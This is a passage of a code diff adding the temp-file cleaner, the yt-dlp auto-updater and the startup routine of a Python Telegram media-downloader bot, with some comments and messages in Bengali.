+        for f in os.listdir(DL_DIR):
+            fp = os.path.join(DL_DIR, f)
+            try:
+                if now - os.path.getmtime(fp) > 3600:
+                    shutil.rmtree(fp, ignore_errors=True)
+            except OSError:
+                pass
+        for k in [k for k, v in LINK_CACHE.items() if now - v[2] > 86400]:
+            LINK_CACHE.pop(k, None)
+
+
+async def auto_updater(bot):
+    """প্রতি ১২ ঘণ্টায় yt-dlp আপডেট চেক — নতুন ভার্সন এলে কোনো ডাউনলোড না চললে নিজে রিস্টার্ট হয়।"""
+    if os.environ.get("AUTO_UPDATE_YTDLP", "1") != "1":
+        return
+    while True:
+        await asyncio.sleep(12 * 3600)
+        try:
+            old = ytdlp_version()
+            rc, _ = await pip_update()
+            importlib.invalidate_caches()
+            if rc == 0 and ytdlp_version() != old:
+                while ACTIVE:
+                    await asyncio.sleep(10)
+                await notify_owners(bot, f"🔄 yt-dlp auto-updated <b>{h(old)} → {h(ytdlp_version())}</b> — restarting…")
+                await asyncio.sleep(1)
+                restart_process()
+        except Exception:
+            log.warning("auto update failed", exc_info=True)
+
+
+async def main():
+    global DL_SEM
+    DL_SEM = asyncio.Semaphore(MAX_PARALLEL)
+    if LOCAL_API:
+        from aiogram.client.telegram import TelegramAPIServer
+        session = AiohttpSession(api=TelegramAPIServer.from_base(LOCAL_API, is_local=True), timeout=3600)
+    else:
+        session = AiohttpSession(timeout=900)
+    bot = Bot(BOT_TOKEN, session=session, default=DefaultBotProperties(parse_mode=ParseMode.HTML))
+    bot.session.middleware(PremiumMW())
+    bot.session.middleware(BoldMW())
+    try:
+        me = await bot.get_me()
+        BOT_USERNAME[0] = me.username or ""
+    except Exception:
+        log.warning("get_me failed", exc_info=True)
+    try:
+        user_cmds = [BotCommand(command="start", description="Start / শুরু"), BotCommand(command="help", description="How to use / সাহায্য"),
+                     BotCommand(command="mp3", description="Audio only / শুধু অডিও"), BotCommand(command="mystats", description="My stats"),
+                     BotCommand(command="cancel", description="Cancel")]
+        await bot.set_my_commands(user_cmds)
+        owner_cmds = user_cmds + [BotCommand(command="panel", description="Admin panel"), BotCommand(command="test", description="Test a link"),
+                                  BotCommand(command="update", description="Update yt-dlp"), BotCommand(command="cookies", description="Upload cookies"),
+                                  BotCommand(command="setpack", description="Premium emoji pack"), BotCommand(command="setemoji", description="Premium emoji setup"),
+                                  BotCommand(command="emojimanager", description="Emoji manager"), BotCommand(command="diag", description="Engine status")]
+        for oid in OWNER_IDS:
+            try:
+                await bot.set_my_commands(owner_cmds, scope=BotCommandScopeChat(chat_id=oid))
+            except Exception:
+                pass
+    except Exception:
+        log.warning("set commands failed", exc_info=True)
+    warn = []
+    if not FFMPEG:
+        warn.append("⚠️ ffmpeg নেই — HD merge ও MP3 বন্ধ")
+    if not JS_RUNTIME:
+        warn.append("⚠️ nodejs/deno নেই — YouTube ফেল করতে পারে")
+    try:
+        await notify_owners(bot, "🟢 <b>Bot started.</b>\n" + tree(f"🔄 yt-dlp <b>{h(ytdlp_version())}</b>",
+                                                                   f"🎞 ffmpeg <b>{'✅' if FFMPEG else '❌'}</b> · ⚙️ JS <b>{h(JS_RUNTIME or '❌')}</b>",
+                                                                   f"🍪 cookies <b>{'✅' if active_cookies() else '—'}</b>", *warn))
+    except Exception:
+        pass
+    asyncio.create_task(temp_cleaner())
+    asyncio.create_task(auto_updater(bot))
+    log.info("Bot startup complete. owners=%s", sorted(OWNER_IDS))
+    await dp.start_polling(bot, allowed_updates=dp.resolve_used_update_types())
+
+
+if __name__ == "__main__":
+    asyncio.run(main())
